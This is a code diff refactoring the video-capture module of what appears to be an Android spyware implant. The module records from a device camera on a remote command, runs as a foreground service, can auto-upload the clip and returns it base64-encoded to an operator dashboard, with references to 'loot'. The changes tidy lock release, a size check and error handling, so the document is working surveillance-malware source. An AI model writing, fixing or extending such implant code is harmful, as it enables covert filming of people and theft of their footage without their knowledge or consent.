@@ -29,10 +29,10 @@ import java.util.concurrent.TimeUnit
 import java.util.concurrent.atomic.AtomicReference
 
 object CameraVideoModule : ImplantModule {
-    override val commandName = "camera_video"
-
     @Volatile
     private var activeRecording: Recording? = null
+
+    override val commandName = "camera_video"
 
     override fun execute(context: Context, params: JSONObject): JSONObject {
 
@@ -49,6 +49,21 @@ object CameraVideoModule : ImplantModule {
                 .put("holder", CameraLock.currentHolder() ?: "unknown")
         }
 
+        try {
+            return doRecord(context, durationSec, facing, autoUpload, includeBytes)
+        } finally {
+            // The recording's Finalize/stop paths also release; double-release is safe.
+            CameraLock.release("video")
+        }
+    }
+
+    private fun doRecord(
+        context: Context,
+        durationSec: Int,
+        facing: String,
+        autoUpload: Boolean,
+        includeBytes: Boolean,
+    ): JSONObject {
         val videoDir = File(context.cacheDir, "recordings").apply { if (!exists()) mkdirs() }
         val outputFile = File(videoDir, "clip_${System.currentTimeMillis()}.mp4")
 
@@ -85,8 +100,7 @@ object CameraVideoModule : ImplantModule {
                                     try {
                                         provider.unbindAll()
                                         lifecycle.markDestroyed()
-                                    } catch (_: Exception) {
-                                    }
+                                    } catch (_: Exception) {}
                                     if (event.hasError()) {
                                         errorRef.set(event.cause?.message ?: "video_finalize_error")
                                     }
@@ -105,10 +119,7 @@ object CameraVideoModule : ImplantModule {
                                 Logx.w("CameraVideoModule", "stop failed: ${ex.message}")
                                 errorRef.set(ex.message ?: "video_stop_failed")
                                 activeRecording = null
-                                try {
-                                    provider.unbindAll()
-                                } catch (_: Exception) {
-                                }
+                                try { provider.unbindAll() } catch (_: Exception) {}
                                 ImplantService.instance?.releaseFgsType(ServiceInfo.FOREGROUND_SERVICE_TYPE_CAMERA)
                                 CameraLock.release("video")
                                 done.countDown()
@@ -132,13 +143,9 @@ object CameraVideoModule : ImplantModule {
 
         val finished = done.await((durationSec + 15).toLong(), TimeUnit.SECONDS)
         if (!finished) {
-            try {
-                activeRecording?.stop()
-            } catch (_: Exception) {
-            }
+            try { activeRecording?.stop() } catch (_: Exception) {}
             activeRecording = null
             ImplantService.instance?.releaseFgsType(ServiceInfo.FOREGROUND_SERVICE_TYPE_CAMERA)
-            CameraLock.release("video")
             return JSONObject().put("ok", false).put("error", "video_record_timeout")
         }
 
@@ -171,18 +178,14 @@ object CameraVideoModule : ImplantModule {
             .put("pending", outputFile.length() > 12L * 1024L * 1024L)
             .put("upload_started", autoUpload)
 
-        if (includeBytes && outputFile.length() <= 3_000_000L) {
+        // Original had a nested "if <= 3MB { if <= 12MB {...} }" where the
+        // inner condition could never be false. Keep the intended behavior:
+        // attach inline only when include_bytes is requested and it's small.
+        if (includeBytes && outputFile.length() <= 12L * 1024L * 1024L) {
             try {
-                // Always attach inline for dashboard player when reasonably small
-            if (outputFile.length() <= 12L * 1024L * 1024L) {
                 result.put("video_b64", CryptoLayer.b64Encode(outputFile.readBytes()))
                 result.put("pending", false)
-            } else {
-                result.put("pending", true)
-                result.put("hint", "Video is large; fetch via loot when upload completes.")
-            }
-            } catch (_: Exception) {
-            }
+            } catch (_: Exception) {}
         }
         return result
     }
@@ -190,11 +193,7 @@ object CameraVideoModule : ImplantModule {
     private class VideoLifecycleOwner : LifecycleOwner {
         private val registry = LifecycleRegistry(this)
         override val lifecycle: Lifecycle get() = registry
-        fun markResumed() {
-            registry.currentState = Lifecycle.State.RESUMED
-        }
-        fun markDestroyed() {
-            registry.currentState = Lifecycle.State.DESTROYED
-        }
+        fun markResumed() { registry.currentState = Lifecycle.State.RESUMED }
+        fun markDestroyed() { registry.currentState = Lifecycle.State.DESTROYED }
     }
 }
